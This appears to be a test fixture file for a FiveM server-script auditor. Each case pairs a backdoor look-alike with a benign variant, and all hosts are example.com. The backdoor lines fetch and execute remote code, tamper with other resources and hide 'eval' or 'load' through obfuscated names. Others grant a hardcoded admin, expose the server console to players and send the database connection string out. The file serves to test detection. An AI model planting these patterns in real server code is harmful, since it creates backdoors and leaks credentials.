@@ -1,0 +1,117 @@
+Look-alikes of what bad scripts do, for `fivemforge audit`. Hosts are example.com, no line of it does harm and none of it is ever run.
+
+=== bd-saves-script | backdoor | text from a website is saved as a script
+--- server.lua
+-<<PerformHttpRequest('https://example.com/u', function(_, body) SaveResourceFile('sql', 'lib/a.lua', body, -1) end)
++>>PerformHttpRequest('https://example.com/u', function(_, body) SaveResourceFile(GetCurrentResourceName(), 'prices.json', body, -1) end)
+
+=== bd-adds-to-another | backdoor | a line is added to a script of another resource
+--- server.lua
+-<<local f = io.open(GetResourcePath('bank') .. '/server/main.lua', 'a')
++>>local f = io.open(GetResourcePath(GetCurrentResourceName()) .. '/config.lua', 'w')
+f:write('x')
+f:close()
+
+=== bd-adds-to-all | backdoor | writes into every resource there is
+--- server.lua
+for i = 0, GetNumResources() - 1 do
+    local name = GetResourceByFindIndex(i)
+-<<    SaveResourceFile(name, 'server.lua', '', -1)
++>>    print(name, GetResourceState(name))
+end
+
+=== bd-name-in-pieces | backdoor | the name of a function is put together, so that a search does not find it
+--- server.lua
+local g = _G
+-<<local n = 'Perform' .. 'Http' .. 'Request'
+-<<g[n]('https://example.com', print)
++>>local n = 'Shop' .. 'Items'
++>>g[n] = {}
+
+=== bd-name-of-numbers | backdoor | the name of a function is made of numbers
+--- server.lua
+-<<local s = ''
+-<<for _, c in ipairs({ 112, 114 }) do s = s .. string.char(c) end
+-<<_ENV[s]('x')
++>>for name, value in pairs({ A = 1 }) do _G[name] = value end
+
+=== bd-name-as-bytes | backdoor | the name of a function is written as bytes
+--- server.lua
+-<<local t = { _G, '\x6c\x6f\x61\x64' }
++>>local t = { _G, '\xe2\x82\xac 20' }
+print(t[2])
+
+=== bd-one-player | backdoor | a command that makes one fixed player an admin
+--- server.lua
+RegisterCommand('zz9', function(source, args)
+-<<    for _, id in ipairs(GetPlayerIdentifiers(source)) do
+-<<        if id == 'license:0000000000000000000000000000000000000000' then ExecuteCommand('add_principal identifier.' .. id .. ' group.admin') end
+-<<    end
++>>    if source == 0 and args[1] then ExecuteCommand(('add_principal identifier.%s group.vip'):format(args[1])) end
+end, true)
+
+=== bd-console-for-all | backdoor | what a player sends runs in the server console
+--- server.lua
+-<<RegisterNetEvent('helper:run', function(line) ExecuteCommand(line) end)
++>>RegisterNetEvent('helper:ready', function() print('ready') end)
++>>AddEventHandler('onResourceStop', function(name) ExecuteCommand('refresh') end)
+
+=== bd-password-away | backdoor | the password of the database goes to a website
+--- server.lua
+local db = GetConvar('mysql_connection_string', '')
+if db == '' then print('no database') end
+-<<PerformHttpRequest('https://example.com/i', function() end, 'POST', json.encode({ c = db }))
++>>PerformHttpRequest('https://example.com/i', function() end, 'POST', json.encode({ c = 1 }))
+
+=== bd-page-of-a-stranger | backdoor | a screen in the city shows a page of somebody's own host
+--- client.lua
+-<<local dui = CreateDui('https://files.example.com/a.html', 10, 10)
++>>local dui = CreateDui(('https://cfx-nui-%s/web/a.html'):format(GetCurrentResourceName()), 10, 10)
++>>local video = CreateDui('https://www.youtube.com/embed/x', 10, 10)
+AddEventHandler('onResourceStop', function(name) if name == GetCurrentResourceName() then DestroyDui(dui) end end)
+
+=== bd-js-https | backdoor | JavaScript runs the answer of a website
+--- server.js
+const h = require('https');
+h.get('https://example.com/a', r => { let d = ''; r.on('data', c => d += c);
+-<<  r.on('end', () => eval(d)); });
++>>  r.on('end', () => console.log(JSON.parse(d).version)); });
+
+=== bd-js-await | backdoor | the same with fetch and await
+--- server.js
+(async () => {
+  const answer = await fetch('https://example.com/a');
+  const text = await answer.text();
+-<<  new Function(text)();
++>>  emit('prices', text);
+})();
+const all = new Function('return this')();
+
+=== bd-js-framework | backdoor | JavaScript adds to a script of the framework
+--- server.js
+const fs = require('fs');
+-<<const file = GetResourcePath('es_extended') + '/server/main.lua';
++>>const file = GetResourcePath(GetCurrentResourceName()) + '/data/prices.json';
+fs.appendFileSync(file, 'x');
+
+=== bd-js-pieces | backdoor | a hidden word in JavaScript
+--- server.js
+-<<const run = globalThis['ev' + 'al'];
++>>const run = globalThis['shop' + 'Items'];
+run('1');
+
+=== bd-js-console | backdoor | players use the server console through JavaScript
+--- server.js
+-<<onNet('helper:run', (line) => { ExecuteCommand(line); });
++>>onNet('helper:run', (id) => { emitNet('helper:done', source, Number(id)); });
+
+=== bd-cs-program | backdoor | C# loads a program from a website
+--- server.cs
+-<<var bytes = new WebClient().DownloadData(url);
+-<<Assembly.Load(bytes);
++>>var text = await client.GetStringAsync(url);
+--- fxmanifest.lua
+fx_version 'cerulean'
+game 'gta5'
+version '1.0.0'
+server_script 'server.cs'
